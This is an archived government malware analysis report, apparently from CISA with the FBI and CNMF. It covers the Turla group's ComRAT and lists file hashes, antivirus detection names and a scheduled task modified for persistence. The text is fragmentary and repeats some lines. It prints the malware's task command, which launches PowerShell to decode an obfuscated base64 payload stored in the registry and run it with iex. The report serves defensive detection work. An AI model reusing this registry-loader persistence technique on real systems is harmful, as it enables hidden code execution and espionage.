@@ -1,0 +1,34 @@
+Archived Content
+In an effort to keep CISA.gov current, the archive contains outdated information that may not reflect current policy or programs.
+Analysis Report
+MAR-10310246-2.v1 – PowerShell Script: ComRAT
+This Malware Analysis Report (MAR) is the result of analytic efforts between the Cybersecurity and Infrastructure Security Agency (CISA), the Cyber National Mission Force (CNMF), and the Federal Bureau of Investigation (FBI). The malware variant, known as
+FBI has high-confidence that Russian-sponsored APT actor Turla, which is an espionage group active for at least a decade, is using ComRAT malware to exploit victim networks. The group is well known for its custom tools and targeted operations.
+00352afc7e7863530e4d68be35ae8b60261fc57560167645697b7bfc0ac0e93d (Communication_module_32.dll)
+134919151466c9292bdcb7c24c32c841a5183d880072b0ad5e8b3a3a830afef8 (corrected.ps1)
+166b1fb3d34b32f1807c710aaa435d181aedbded1e7b4539ffa931c2b2cdd405 (Communication_module_64.dll)
+44d6d67b5328a4d73f72d8a0f9d39fe4bb6539609f90f169483936a8b3b88316 (ComRATv4.exe)
+a3170c32c09fc85cdda778a5c20a3dab144b6d1dd9996ba8340866e0081c7642 (Decode_PowerShell.ps1)
+134919151466c9292bdcb7c24c32c841a5183d880072b0ad5e8b3a3a830afef8
+corrected.ps1
+C:\Windows\System32\Tasks\Microsoft\Windows\Customer Experience Improvement Program\Consolidator
+<Source>$(@%systemRoot%\system32\wsqmcons.exe,-106)</Source>
+<Author>$(@%systemRoot%\system32\wsqmcons.exe,-108)</Author>
+<Description>$(@%systemRoot%\system32\wsqmcons.exe,-107)</Description>
+<Command>%SystemRoot%\System32\wsqmcons.exe</Command>
+<Source>$(@%systemRoot%\system32\wsqmcons.exe,-106)</Source>
+<Author>$(@%systemRoot%\system32\wsqmcons.exe,-108)</Author>
+<Description>$(@%systemRoot%\system32\wsqmcons.exe,-107)</Description>
+<Command>cmd.exe</Command>
+<Arguments>/c "%SystemRoot%\System32\wsqmcons.exe &amp; PowerShell.exe -v 2 "$GS459ea = 'KVYYOBBA4331110uhyicnoor';
+[Text.Encoding]::ASCII.GetString([Convert]::\"Fr`omBa`se6`4Str`ing\"((gp HKLM:\SOFTWARE\Microsoft\SQMClient\Windows).WSqmCons))|iex;
+The modification of the scheduled task illustrated below indicates the primary purpose of this task modification is to decode and execute a PowerShell script contained within the registry key HKLM:\SOFTWARE\Microsoft\SQMClient\Windows = WSqmCons:
+<Command>cmd.exe</Command>
+<Arguments>/c "%SystemRoot%\System32\wsqmcons.exe &amp; PowerShell.exe -v 2 "$GS459ea = 'KVYYOBBA4331110uhyicnoor';
+[Text.Encoding]::ASCII.GetString([Convert]::\"Fr`omBa`se6`4Str`ing\"((gp HKLM:\SOFTWARE\Microsoft\SQMClient\Windows).WSqmCons))|iex;
+Decode_PowerShell.ps1
+ComRATv4.exe
+49152:jTRjrgdOU9p1PZH/JNTFTJT5dwIwzQJH:PRCBNTBwAH
+Trojan/Win64.Turla
+a variant of Win64/Turla.BX trojan
+"%TEMP%\iecache.bin" ==> an AES-256-XTS encrypted VFS FAT16 format, containing the malware configuration and the logs files. (The encryption key is generated during runtime and stored in the Windows registry).
